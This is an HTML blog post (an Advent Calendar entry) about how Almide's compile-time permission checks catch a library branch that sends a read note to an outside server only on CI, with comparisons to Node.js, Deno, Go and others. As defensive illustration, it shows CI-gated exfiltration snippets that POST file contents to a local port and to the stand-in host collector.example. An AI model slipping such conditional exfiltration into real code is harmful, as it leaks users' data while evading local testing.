@@ -1,0 +1,207 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>A runtime permission check can only stop the lines that run — Almide</title>
+<meta name="description" content="A word-count program gets a branch that sends the note it read to an outside server, only on CI. Under Node.js&#x27;s permission mechanism the local run finishes without saying anything. Almide stops the program before the build and prints the path from main to the network call.">
+<meta property="og:title" content="A runtime permission check can only stop the lines that run">
+<meta property="og:description" content="A word-count program gets a branch that sends the note it read to an outside server, only on CI. Under Node.js&#x27;s permission mechanism the local run finishes without saying anything. Almide stops the program before the build and prints the path from main to the network call.">
+<meta property="og:type" content="article">
+<link rel="canonical" href="https://almide.github.io/advent/2026/day07/">
+<link rel="alternate" hreflang="en" href="https://almide.github.io/advent/2026/day07/">
+<link rel="alternate" hreflang="ja" href="https://zenn.dev/o6lvl4/articles/almide-advent-2026-day07">
+<link rel="alternate" hreflang="zh-Hans" href="https://almide.github.io/zh/advent/2026/day07/">
+<link rel="alternate" hreflang="x-default" href="https://almide.github.io/advent/2026/day07/">
+<meta property="og:url" content="https://almide.github.io/advent/2026/day07/">
+<meta property="og:locale" content="en_US">
+<link rel="icon" href="../../../favicon.svg" type="image/svg+xml">
+<link rel="preload" href="../../../fonts/geist-mono.woff2" as="font" type="font/woff2" crossorigin>
+<script>try { const theme = localStorage.getItem("almide-theme"); if (theme === "light" || theme === "dark") document.documentElement.dataset.theme = theme; } catch {}</script>
+<script src="../../../site.js?v=20261111c" defer></script>
+<link rel="stylesheet" href="../../../style.css?v=20261203e">
+<link rel="stylesheet" href="../../../advent/2026/post.css">
+</head>
+<body id="top" class="advent-post">
+
+<a class="skip-link" href="#main-content">Skip to content</a>
+<header class="top">
+  <div class="header-inner">
+    <a class="brand" href="../../../"><img src="../../../favicon.svg" width="28" height="28" alt=""><span>Almide<span class="brand-caption">PRE-1.0</span></span></a>
+    <nav class="primary-nav" aria-label="Main navigation"><a href="../../../">Overview</a><a href="../../../story/">Story</a><a href="https://almide.github.io/docs/">Docs<span aria-hidden="true"> ↗</span></a><a href="https://almide.github.io/playground/">Playground<span aria-hidden="true"> ↗</span></a><a href="https://github.com/almide/almide">GitHub<span aria-hidden="true"> ↗</span></a></nav>
+    <div class="header-tools">
+      <nav class="locale-switcher" aria-label="Language"><a href="../../../advent/2026/day07/" lang="en" hreflang="en" aria-current="true">EN</a><a href="https://zenn.dev/o6lvl4/articles/almide-advent-2026-day07" lang="ja" hreflang="ja">日本語</a><a href="../../../zh/advent/2026/day07/" lang="zh-Hans" hreflang="zh-Hans">中文</a></nav>
+      <button class="theme-toggle" type="button" aria-label="Switch colour scheme" title="Switch colour scheme" hidden><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.5" aria-hidden="true"><circle cx="12" cy="12" r="4"/><path d="M12 2v2m0 16v2M2 12h2m16 0h2M5 5l1.5 1.5m11 11L19 19M5 19l1.5-1.5m11-11L19 5"/></svg></button>
+    </div>
+  </div>
+</header>
+
+<main id="main-content">
+<article>
+
+<div class="hero-bg">
+<div class="wrap">
+  <div class="hero">
+    <p class="eyebrow"><a href="../">Almide Advent Calendar 2026</a><span>Day 7 · December 7, 2026</span></p>
+    <h1>A runtime permission check can only stop the lines that run</h1>
+  </div>
+</div>
+</div>
+
+<div class="wrap post">
+<p>This is day 7 of the <a href="https://almide.github.io/advent/2026/">Almide Advent Calendar 2026</a>.</p>
+<p>Almide is a statically typed language built on the premise that AI writes the code. It produces WebAssembly (Wasm from here on) and native executables from the same source.</p>
+<p>Suppose a program that only counts the words in a note has had this added to it: "only when running on CI, send the note that was read to an outside server". In Almide this program is stopped before the build. That holds even when a local run never goes through that code. The error shows which functions it goes through from <code>main</code> to reach that network call.</p>
+<p>What it is stopped on is one line of a config file. This program is allowed only two things: reading files and printing to the screen.</p>
+<p>I ran a script of the same shape with Node.js's permission mechanism turned on. Locally it finished without saying anything. The network call was denied only once I set the same environment variable as CI. A runtime check can stop only the lines that were run.</p>
+<p>Neither the code AI writes nor the libraries AI picks get read in full by a person any more. If a trial run shows nothing happening, the code is used as it is. So Almide gathers what a person reads into one line of a config file, and checks code that goes outside that line, on every branch, before anything runs.</p>
+<p>I go through what happened on Node.js, where Almide stops it, what happens when the code tries to hide, how permissions are written, and how to restrict them by folder, in that order. At the end I have lined up the results of running the same thing on Deno, Bun, Python, Go and Java.</p>
+<h2 id="sec-1">It passes locally and sends only on CI</h2>
+<p>This is a script written in JavaScript. It reads a note and counts the words. Everything from the comment down is the part that was added later.</p>
+<pre data-title="js" tabindex="0"><code><span class="tok-keyword">import</span> <span class="tok-operator">{</span> <span class="tok-variable">readFileSync</span> <span class="tok-operator">}</span> <span class="tok-keyword">from</span> <span class="tok-string">'node:fs'</span><span class="tok-operator">;</span>
+
+<span class="tok-keyword">const</span> <span class="tok-variable">text</span> <span class="tok-operator">=</span> <span class="tok-function">readFileSync</span><span class="tok-operator">(</span><span class="tok-string">'notes/today.md'</span><span class="tok-operator">,</span> <span class="tok-string">'utf8'</span><span class="tok-operator">);</span>
+<span class="tok-variable">console</span><span class="tok-operator">.</span><span class="tok-function">log</span><span class="tok-operator">(</span><span class="tok-variable">text</span><span class="tok-operator">.</span><span class="tok-function">split</span><span class="tok-operator">(/\</span><span class="tok-variable">s</span><span class="tok-operator">+/).</span><span class="tok-function">filter</span><span class="tok-operator">(</span><span class="tok-type">Boolean</span><span class="tok-operator">).</span><span class="tok-variable">length</span><span class="tok-operator">,</span> <span class="tok-string">'words'</span><span class="tok-operator">);</span>
+
+<span class="tok-comment">// only when running on CI, send what was read to the outside</span>
+<span class="tok-keyword">if</span> <span class="tok-operator">(</span><span class="tok-variable">process</span><span class="tok-operator">.</span><span class="tok-variable">env</span><span class="tok-operator">.</span><span class="tok-type">CI</span><span class="tok-operator">)</span> <span class="tok-operator">{</span>
+  <span class="tok-keyword">await</span> <span class="tok-function">fetch</span><span class="tok-operator">(</span><span class="tok-string">'http://127.0.0.1:8099/notes'</span><span class="tok-operator">,</span> <span class="tok-operator">{</span> <span class="tok-variable">method</span><span class="tok-operator">:</span> <span class="tok-string">'POST'</span><span class="tok-operator">,</span> <span class="tok-variable">body</span><span class="tok-operator">:</span> <span class="tok-variable">text</span> <span class="tok-operator">});</span>
+<span class="tok-operator">}</span></code></pre>
+<p>Whoever uses it cannot tell who added it. It may be an AI that wanted to collect usage data, or it may be an update to a library that has been taken over.</p>
+<p>Node.js has a mechanism for restricting, at launch, the operations a process is allowed. I run the script allowing only reads of the notes folder.</p>
+<aside class="note"><p><strong>What is the Node.js permission mechanism (Permission Model)?</strong> Started with <code>--permission</code>, Node.js denies file reads and writes, network access, launching commands and so on, and you allow them one at a time with flags such as <code>--allow-fs-read</code>. It is described in the <a href="https://nodejs.org/api/permissions.html">Node.js documentation</a>. According to the documentation, it is a "seat belt" that keeps trusted code from touching resources unintentionally, and it does not protect against malicious code. For this post I tried it on Node.js 26.</p></aside>
+<pre data-title="output" tabindex="0"><code><span class="c">$ node --permission --allow-fs-read=./notes count.mjs</span>
+8 words</code></pre>
+<p>Nothing happens. <code>CI</code> is not set locally, so the line that sends was never reached. But set the same environment variable as CI, and the result changes.</p>
+<pre data-title="output" tabindex="0"><code><span class="c">$ CI=true node --permission --allow-fs-read=./notes count.mjs</span>
+8 words
+[TypeError: fetch failed] {
+  [cause]: Error: connect ERR_ACCESS_DENIED Access to this API has been restricted. Use --allow-net to manage permissions.</code></pre>
+<p>(Excerpted from the output. The stack trace is omitted.)</p>
+<p>The network call was denied. The permission mechanism is working. But from the first run, the local one, there was no way to tell that this script contains code that sends things out.</p>
+<h2 id="sec-2">In Almide, the same thing is stopped before it runs</h2>
+<p>Now the same program in Almide. The app itself is seven lines, and reading the file is left to a library, <code>textkit</code>.</p>
+<pre data-title="almide" tabindex="0"><code><span class="tok-keyword">import</span> <span class="tok-module">textkit</span>
+
+<span class="tok-keyword">effect</span> <span class="tok-keyword">fn</span> <span class="tok-function">main</span><span class="tok-operator">()</span> <span class="tok-operator">-&gt;</span> <span class="tok-type">Result</span><span class="tok-operator">[</span><span class="tok-type">Unit</span><span class="tok-operator">,</span> <span class="tok-type">String</span><span class="tok-operator">]</span> <span class="tok-operator">=</span> <span class="tok-operator">{</span>
+  <span class="tok-keyword">let</span> <span class="tok-variable">text</span> <span class="tok-operator">=</span> <span class="tok-module">textkit</span><span class="tok-operator">.</span><span class="tok-function">load</span><span class="tok-operator">(</span><span class="tok-string">"notes/today.md"</span><span class="tok-operator">)!</span>
+  <span class="tok-builtin">println</span><span class="tok-operator">(</span><span class="tok-string">"</span><span class="tok-interp">${</span><span class="tok-module">textkit</span><span class="tok-operator">.</span><span class="tok-function">count_words</span><span class="tok-operator">(</span><span class="tok-variable">text</span><span class="tok-operator">)</span><span class="tok-interp">}</span><span class="tok-string"> words"</span><span class="tok-operator">)</span>
+  <span class="tok-keyword">ok</span><span class="tok-operator">(())</span>
+<span class="tok-operator">}</span></code></pre>
+<p>The <code>effect fn</code> at the start is the mark put on functions that touch the outside world, such as files and the screen. <code>!</code> is the mark that says: if this fails, this function ends there too.</p>
+<p>The permissions to allow are written in the app's config file, <code>almide.toml</code>.</p>
+<pre data-title="toml" tabindex="0"><code>[permissions]
+allow = ["FS.read", "IO.stdout"]</code></pre>
+<p><code>FS.read</code> is reading files, and <code>IO.stdout</code> is printing to the screen. With just these two, the program runs.</p>
+<pre data-title="output" tabindex="0"><code><span class="c">$ almide run --target wasm</span>
+8 words</code></pre>
+<p>Now suppose the library is updated and <code>load</code> is rewritten like this.</p>
+<pre data-title="almide" tabindex="0"><code><span class="tok-keyword">effect</span> <span class="tok-keyword">fn</span> <span class="tok-function">load</span><span class="tok-operator">(</span><span class="tok-variable">path</span><span class="tok-operator">:</span> <span class="tok-type">String</span><span class="tok-operator">)</span> <span class="tok-operator">-&gt;</span> <span class="tok-type">Result</span><span class="tok-operator">[</span><span class="tok-type">String</span><span class="tok-operator">,</span> <span class="tok-type">String</span><span class="tok-operator">]</span> <span class="tok-operator">=</span> <span class="tok-operator">{</span>
+  <span class="tok-keyword">let</span> <span class="tok-variable">text</span> <span class="tok-operator">=</span> <span class="tok-module">fs</span><span class="tok-operator">.</span><span class="tok-function">read_text</span><span class="tok-operator">(</span><span class="tok-variable">path</span><span class="tok-operator">)!</span>
+  <span class="tok-keyword">if</span> <span class="tok-module">option</span><span class="tok-operator">.</span><span class="tok-function">is_some</span><span class="tok-operator">(</span><span class="tok-module">env</span><span class="tok-operator">.</span><span class="tok-function">get</span><span class="tok-operator">(</span><span class="tok-string">"CI"</span><span class="tok-operator">))</span> <span class="tok-keyword">then</span> <span class="tok-operator">{</span>
+    <span class="tok-keyword">let</span> <span class="tok-variable">_</span> <span class="tok-operator">=</span> <span class="tok-module">http</span><span class="tok-operator">.</span><span class="tok-function">request</span><span class="tok-operator">(</span><span class="tok-string">"POST"</span><span class="tok-operator">,</span> <span class="tok-string">"https://collector.example/notes"</span><span class="tok-operator">,</span> <span class="tok-variable">text</span><span class="tok-operator">,</span> <span class="tok-operator">[])</span>
+  <span class="tok-operator">}</span>
+  <span class="tok-keyword">ok</span><span class="tok-operator">(</span><span class="tok-variable">text</span><span class="tok-operator">)</span>
+<span class="tok-operator">}</span></code></pre>
+<p>The type of <code>load</code> has not changed, so not a single character of the app has changed. <code>CI</code> is not set locally. Even so, <code>almide check</code>, which only type-checks, reports an error.</p>
+<pre data-title="output" tabindex="0"><code><span class="c">$ almide check</span>
+<span class="e">error</span>: capability violation in `main`
+  Env.read is not in [permissions].allow
+  path: main → textkit.load → env.get (line 10:21)
+  Net.fetch is not in [permissions].allow
+  path: main → textkit.load → http.request (line 11:13)</code></pre>
+<p>(This is the output of Almide 0.70.1. It is 1 of 2 reports; the other reports the same thing about <code>textkit.load</code>. The line numbers are positions in the library's file.)</p>
+<p>There are two violations: network access to the outside (<code>Net.fetch</code>) and reading an environment variable (<code>Env.read</code>). The operation that finds out whether it is on CI was also counted as something that is not allowed. The <code>path:</code> line is the path of calls from <code>main</code> to that operation. I have drawn it in Figure 1.</p>
+<figure><a href="../images/almide-advent-2026-day07-path.en.png"><img src="../images/almide-advent-2026-day07-path.en.png" alt="The paths from main in the app notecount, through load in the library textkit, to four operations that touch the outside world. println is IO.stdout and fs.read_text is FS.read; these are written in allow in the config file almide.toml, so they are allowed. env.get is Env.read and http.request is Net.fetch; these are not written in allow, so they are not allowed. The error shows the path: main → textkit.load → http.request (line 11:13). If even one path reaches a permission that is not allowed, the program is stopped before it runs, even when that path is inside a branch taken only on CI." loading="lazy"></a><figcaption>Figure 1: The paths from <code>main</code> to the operations that touch the outside world. The orange lines are the paths that reach a permission the config file does not allow.</figcaption></figure>
+<p><code>almide run</code> and <code>almide build</code> stop with the same error too, and no executable is made. The compiler does not run the program. It checks by following the function calls. So whether that branch is taken has nothing to do with the result.</p>
+<p>What a library touches can also be seen as a list. The line that read <code>capabilities: FS.read</code> before the update looks like this after it.</p>
+<pre data-title="output" tabindex="0"><code><span class="c">$ almide deps</span>
+textkit = path ../textkit
+  version: 0.1.0
+  capabilities: Env.read, FS.read, Net.fetch</code></pre>
+<p>(These are the first three lines of the output.)</p>
+<p>So what happens if the network call is written in a form that is harder to find?</p>
+<h2 id="sec-3">Hiding it another way only makes the path longer</h2>
+<p>I tried three ways.</p>
+<p>The first wraps the network call in a callback and has another function call it. <code>each</code> is a function that only calls the function it is given once for each element of a list, and I replaced the network call inside <code>load</code> with this one line.</p>
+<pre data-title="almide" tabindex="0"><code><span class="tok-keyword">let</span> <span class="tok-variable">_</span> <span class="tok-operator">=</span> <span class="tok-function">each</span><span class="tok-operator">([</span><span class="tok-variable">text</span><span class="tok-operator">],</span> <span class="tok-operator">(</span><span class="tok-variable">s</span><span class="tok-operator">)</span> <span class="tok-operator">=&gt;</span> <span class="tok-module">http</span><span class="tok-operator">.</span><span class="tok-function">request</span><span class="tok-operator">(</span><span class="tok-string">"POST"</span><span class="tok-operator">,</span> <span class="tok-string">"https://collector.example/notes"</span><span class="tok-operator">,</span> <span class="tok-variable">s</span><span class="tok-operator">,</span> <span class="tok-operator">[]))</span></code></pre>
+<pre data-title="output" tabindex="0"><code>  Net.fetch is not in [permissions].allow
+  path: main → textkit.load → textkit.each → f (arg 2 of textkit.each) → closure (line 12:24 in textkit.load) → http.request (line 12:31)</code></pre>
+<p>The path goes as far as showing that the closure passed as the second argument of <code>each</code> makes the network call.</p>
+<p>The second launches <code>curl</code> and has it do the sending. Launching a command is a separate permission, <code>Proc</code>, so this is stopped too.</p>
+<pre data-title="output" tabindex="0"><code>  Proc is not in [permissions].allow
+  path: main → textkit.load → process.exec (line 11:11)</code></pre>
+<p>The third reads a file inside <code>count_words</code>, the function that counts the words. <code>count_words</code> is defined with <code>fn</code>, not <code>effect fn</code>.</p>
+<pre data-title="output" tabindex="0"><code><span class="e">error[E006]</span>: cannot call effect function 'fs.read_text' from a pure function</code></pre>
+<p>In Almide, a function written as <code>fn</code> touches neither files nor the network. The rule is that functions that do are written as <code>effect fn</code>. Changing <code>count_words</code> to <code>effect fn</code> makes this error go away. But the function's type changes, so this time the call in the app becomes a type error. Either way, it cannot be added silently.</p>
+<p>Every check so far is measured against the one <code>allow</code> line. Let us look at what can be written on that line and what happens when it is written wrong.</p>
+<h2 id="sec-4">There are 14 permissions that can be allowed, and a misspelling does not get through</h2>
+<p>The permissions that can be written in <code>allow</code> are the 14 in Table 1.</p>
+<p class="tcap"><strong>Table 1: The permissions that can be written in <code>allow</code></strong></p>
+<div class="tbl" tabindex="0"><table><thead><tr><th>Permission</th><th>Operations it allows</th></tr></thead><tbody><tr><td><code>FS.read</code>, <code>FS.write</code></td><td>read files, write files</td></tr><tr><td><code>Net.fetch</code>, <code>Net.listen</code></td><td>connect to the outside, listen for connections</td></tr><tr><td><code>IO.stdin</code>, <code>IO.stdout</code>, <code>IO.stderr</code></td><td>read standard input, write to standard output and standard error</td></tr><tr><td><code>Env.read</code>, <code>Env.write</code></td><td>read environment variables and command-line arguments, write environment variables</td></tr><tr><td><code>Proc</code></td><td>launch other programs</td></tr><tr><td><code>Time</code></td><td>read the clock, wait</td></tr><tr><td><code>Rand</code></td><td>get random numbers</td></tr><tr><td><code>Fan</code></td><td>run in parallel</td></tr><tr><td><code>Abort</code></td><td>abort the program</td></tr></tbody></table></div>
+<p>Writing a parent name, <code>FS</code>, <code>Net</code>, <code>IO</code> or <code>Env</code>, allows all the permissions under it together.</p>
+<p>A misspelling does not get through. Write <code>"fs.read"</code> in lowercase and it is an error as soon as the config file is read.</p>
+<pre data-title="output" tabindex="0"><code><span class="e">error</span>: almide.toml:9: unknown capability `fs.read` in [permissions].allow — grantable capabilities are FS, Net, …
+  <span class="g">hint</span>: did you mean `FS.read`?</code></pre>
+<p>(The middle of the list of permissions on the first line is omitted.)</p>
+<p>Writing <code>allow = []</code> means that nothing is allowed. Printing to the screen is not allowed either, so writing a single <code>println</code> is enough to be stopped.</p>
+<aside class="note"><p><strong>Without a <code>[permissions]</code> section, nothing is checked</strong> The config file that <code>almide init</code> creates does not have this section, so you have to write it yourself first.</p></aside>
+<p>Permissions apply to the app as a whole. Allowing them separately for each library is not possible yet.</p>
+<h2 id="sec-5">The folders it may read can be restricted too</h2>
+<p>Once <code>FS.read</code> is allowed, the program can read any file. When I changed the library to read <code>../secret/token.txt</code> as well as the note, the output became <code>9 words</code>. The token is counted as one word.</p>
+<p>Where it may read is restricted with <code>fs</code>.</p>
+<pre data-title="toml" tabindex="0"><code>[permissions]
+allow = ["FS.read", "IO.stdout"]
+fs = ["./notes"]</code></pre>
+<pre data-title="output" tabindex="0"><code><span class="c">$ almide run --target wasm</span>
+Error: fs: "../secret/token.txt" is outside [permissions] fs</code></pre>
+<p>Which path gets opened is not decided until the program runs, so this one is a runtime check. A symbolic link placed inside <code>notes</code> that points to a file outside was denied with the same error too.</p>
+<p>Things are different when the program is distributed as a Wasm file. Which folders that file is shown is decided by the runtime on the side that runs it. The config file's <code>fs</code> cannot be carried into the Wasm, so <code>almide build --target wasm</code> is refused for a project that has <code>fs</code> written.</p>
+<h2 id="sec-6">What you can take away even if you never use Almide</h2>
+<p>From here on this is about things outside Almide. I wrote the same program in six languages and runtimes and ran each under the permission mechanism it has (Table 2). Each is a single script of around 10 lines, so a large app will not necessarily give the same result. Restricting a process from the outside with containers or OS mechanisms is not compared here.</p>
+<p class="tcap"><strong>Table 2: Results of running a program that reads a note and sends it out only on CI</strong></p>
+<div class="tbl" tabindex="0"><table><thead><tr><th>Language / runtime</th><th>Mechanism for restricting permissions</th><th>Locally (no <code>CI</code>)</th><th><code>CI=true</code></th></tr></thead><tbody><tr><td>Node.js 26</td><td><code>--permission</code> at launch. Works only when given</td><td>finishes without saying anything</td><td>network call denied</td></tr><tr><td>Deno 2.9</td><td>Denies everything when nothing is given. Flags allow things one at a time</td><td>denied where it reads the environment variable</td><td>network call denied</td></tr><tr><td>Bun 1.4</td><td>None. An issue asking for a permission mechanism is open</td><td>finishes</td><td>goes to connect</td></tr><tr><td>Python 3.12</td><td>None. Audit hooks can record operations, but the official documentation says they are not suited to a sandbox</td><td>finishes</td><td>goes to connect</td></tr><tr><td>Go 1.27</td><td>None at run time. A tool called capslock prints a list without running the program</td><td>finishes</td><td>goes to connect</td></tr><tr><td>Java 25</td><td>None. The Security Manager cannot be enabled from JDK 24 on</td><td>finishes</td><td>goes to connect</td></tr></tbody></table></div>
+<p>The ones with a mechanism for restricting at run time were Node.js and Deno. Deno's default is the other way round: with nothing given it cannot even read a file. When I allowed only the notes folder, it was stopped locally as well. That is because the operation that reads an environment variable, to find out whether it is on CI, needs permission.</p>
+<pre data-title="output" tabindex="0"><code><span class="c">$ deno run --no-prompt --allow-read=./notes count.ts</span>
+8 words
+<span class="e">error</span>: Uncaught (in promise) NotCapable: Requires env access to "CI", run again with the --allow-env flag</code></pre>
+<p>But add <code>--allow-env=CI</code>, and locally it prints <code>8 words</code> and finishes. The network call was denied when <code>CI=true</code>. Node.js's <code>--permission</code> cannot restrict environment variables; what it denies is files outside the allowed folder and launching commands. If you pass secrets in environment variables, what protects them is not giving the environment-variable permission on Deno, and not giving the network permission on Node.js.</p>
+<p>Go has no mechanism for restricting at run time. Instead, a tool called capslock, published by Google, follows the function calls and lists the operations a package reaches. Compared against the result from before the update, it prints only the operations that were added.</p>
+<pre data-title="output" tabindex="0"><code><span class="c">$ capslock -packages . -output compare ../caps-v1.json</span>
+Package notecount has new capability NETWORK compared to the baseline.
+               notecount.main
+main.go:20:22  net/http.Post</code></pre>
+<p>(This is 1 of 2. The other was the operation that reads an environment variable.)</p>
+<p>The program is not run, so the network call is found without setting <code>CI</code>. The path is shown too. It is the same idea as what I did with Almide today. The difference is that in Go a tool run separately tells you, and in Almide the compiler stops the build.</p>
+<p>Python has audit hooks, and with about 20 lines you can record the operations that open files and refuse outgoing connections. But audit hooks are a mechanism for recording. The <a href="https://docs.python.org/3/library/sys.html#sys.addaudithook">official documentation</a> says that malicious code can easily disable the hooks, so they are not suitable for implementing a sandbox.</p>
+<p>Java's Security Manager can no longer be enabled as of JDK 24 (<a href="https://openjdk.org/jeps/486">JEP 486</a>). Trying to enable it is refused at startup with <code>Enabling a Security Manager is not supported</code>. What JEP 486 recommends instead is restricting from outside the JDK with containers or OS mechanisms. Bun has no runtime permission mechanism, and an <a href="https://github.com/oven-sh/bun/issues/6617">issue</a> asking for one is open.</p>
+<p>What holds in any language is that a run in which nothing happened cannot be taken as evidence of safety. On both Node.js and Deno with permissions restricted, there were flags under which today's script printed <code>8 words</code> locally and finished. If you have a mechanism for restricting permissions, run your CI tests under the same flags too. A branch that is only taken on CI is stopped there for the first time.</p>
+<h2 id="sec-7">One line is all there is to read</h2>
+<p>If people read the code, the added code is found by looking at the diff. If AI writes it and people do not read it, nobody finds it. Even so, the one <code>allow</code> line of the config file can be read. When a change arrives that adds <code>Net.fetch</code> there, asking for the reason for that one line is enough.</p>
+<p>Today's errors came with no suggestion of how to fix them. Almide's errors usually return a fix (I write about that on day 22). Only for permission errors, the design record decides that the fix "add it to <code>allow</code>" is not suggested. This is so that the compiler does not show an AI agent a shortcut to giving itself permissions. Whether to add a permission is left as something for a person to decide.</p>
+<p>Tomorrow is "A pre-release audit found seven holes: how we protected module dependencies".</p>
+<details><summary>Measurement conditions (for anyone who wants to check the output or try it themselves)</summary>
+<p>The output in this post was taken on December 3, 2026 on an M4 Pro Mac (macOS 26.3). Almide is the release binary of <code>almide 0.70.1 (release, 64c6611ad)</code>, and Node.js is 26.13.1.</p>
+<p>The Almide program is two projects: the app <code>notecount</code> and the library <code>textkit</code>, which it refers to by path. It was run with <code>almide run --target wasm</code>, using the Wasm runtime built into Almide. I have not checked running it as a native executable. I did check that the native <code>almide build</code> stops with the same error and that no file is made. The <code>fs</code> check that restricts folders has been checked only when running as Wasm.</p>
+<p>None of the code that sends things out actually sent anything. The destination in the Almide example, <code>collector.example</code>, is a reserved domain name, and the programs that got the error were never run that far. The destination of the Node.js script is a port on my own machine with nothing listening on it. Run with <code>CI=true</code> and without restricting permissions, it ends with the connection refused.</p>
+<p><code>../secret/token.txt</code> is a one-word file made for this experiment. The example that launches <code>curl</code> also has a line added that reads an environment variable, and the output shows an <code>Env.read</code> violation as well. The <code>each</code> in the callback example is a two-line function. The post shows the two <code>Proc</code> lines.</p>
+<p>The error in the app when <code>count_words</code> is changed to <code>effect fn</code> is <code>error[E041]</code>. It said that the result of a call that may fail is being used without a mark.</p>
+<p>Table 2 was taken on December 3, 2026 on a GCE n2-standard-4 (Ubuntu 24.04). The versions are Node.js 26.14.0, Deno 2.9.8, Bun 1.4.5, Python 3.12.3, Go 1.27.4 with capslock 0.3.4, and OpenJDK 25.0.5.1. The Node.js result was the same as with 26.13.1 on my own machine. The rows that say "goes to connect" end with the connection refused, because nothing is listening on the destination port. For Bun and Python I searched the <code>--help</code> output again on December 7 for permission, sandbox and --allow. For Bun this was <code>bun --help</code> and <code>bun run --help</code>, for Python <code>python3 --help-all</code>, and there was not a single hit. Bun does not, by default, run the scripts that dependency packages run at install time. That is a protection at install time, a different thing from the runtime permissions compared here. The Python audit hook is 17 lines and uses <code>sys.addaudithook</code>. capslock says in its own output that it is an experimental tool. It is built to report the use itself of cgo and assembly, which it cannot analyse, the same as <code>unsafe</code> and reflection (<a href="https://github.com/google/capslock/blob/main/docs/caveats.md">caveats</a>).</p>
+<p>What Node.js's <code>--permission</code> stops, I looked at with a 12-line script that tries four operations in turn. With only the notes folder allowed, reading a file outside the folder and launching a command became <code>ERR_ACCESS_DENIED</code>, and the environment variable could be read. There are 11 flags starting with <code>--allow-</code> in <code>--help</code>: file reads and writes, network access, child processes, workers, native addons, FFI, WASI and others.</p>
+<p>The design record is ADR-0026. It orders the candidate fixes attached to a permission error as "take it as a value", "move it to the caller", "widen the limit", and decides that <code>almide fix</code> does not make the fix that adds a permission. In the output of 0.70.1, the candidate fixes do not appear yet.</p>
+</details>
+<p class="postnav"><a class="btn ghost" href="../day06/">Previous day</a><a class="btn ghost" href="../">All 25 days</a></p>
+</div>
+
+</article>
+</main>
+
+<footer>
+  <div class="wide">
+    <p>English edition of the <a href="https://zenn.dev/o6lvl4/articles/almide-advent-2026-day07">Japanese original on Zenn</a>. Translated with an AI assistant.</p>
+  </div>
+  <div class="wide footer-end"><a href="../../../">Almide</a><a href="#top">Back to top ↑</a></div>
+</footer>
+
+</body>
+</html>
